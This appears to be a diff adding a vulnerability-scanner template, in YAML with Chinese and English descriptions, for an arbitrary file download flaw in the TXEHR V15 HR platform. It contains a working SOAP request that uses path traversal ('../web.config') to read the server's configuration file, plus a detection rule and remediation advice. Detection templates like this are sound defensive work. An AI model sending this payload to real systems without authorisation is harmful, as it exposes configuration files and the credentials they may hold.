@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1756
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Service/DownloadTemplate.asmx
+    Headers: |-
+      Cookie: ASP.NET_SessionId=f40br0ilcoosnxgllqrmltkd
+      Priority: u=1
+      SOAPAction: [http://tempuri.org/DownloadFile](http://tempuri.org/DownloadFile)
+      Content-Type: text/xml;charset=UTF-8
+    PostData: |-
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:tem="http://tempuri.org/">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <tem:DownloadFile>
+      <!--type: string-->
+      <tem:path>../web.config</tem:path>
+      </tem:DownloadFile>
+      </soapenv:Body>
+      </soapenv:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: <configuration
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 同享TXEHR V15人力管理管理平台DownloadFile存在任意文件下载漏洞
+    Description: |-
+      路径穿越/文件读取读取特征文件（web.config），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: body="/Assistant/Default.aspx"
+  en:
+    Name: TXEHR Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (web.config); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: TXEHR
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
